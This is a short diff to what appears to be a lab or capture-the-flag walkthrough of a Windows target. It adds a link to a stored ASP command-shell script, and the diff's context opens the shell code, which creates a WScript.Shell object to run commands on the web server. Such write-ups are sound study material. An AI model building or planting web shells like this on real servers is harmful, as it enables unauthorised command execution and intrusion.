@@ -136,6 +136,8 @@ The `nt4wrksv` share is mirrored at `http://$TARGET:49663/nt4wrksv/`. Files drop
 
 ### 3a. Build a classic ASP shell
 
+The recorded page is stored as [asp-command-shell.asp](../../../scripts/web-shells/asp-command-shell.asp).
+
 ```asp
 <%
 Set objShell = CreateObject("WScript.Shell")
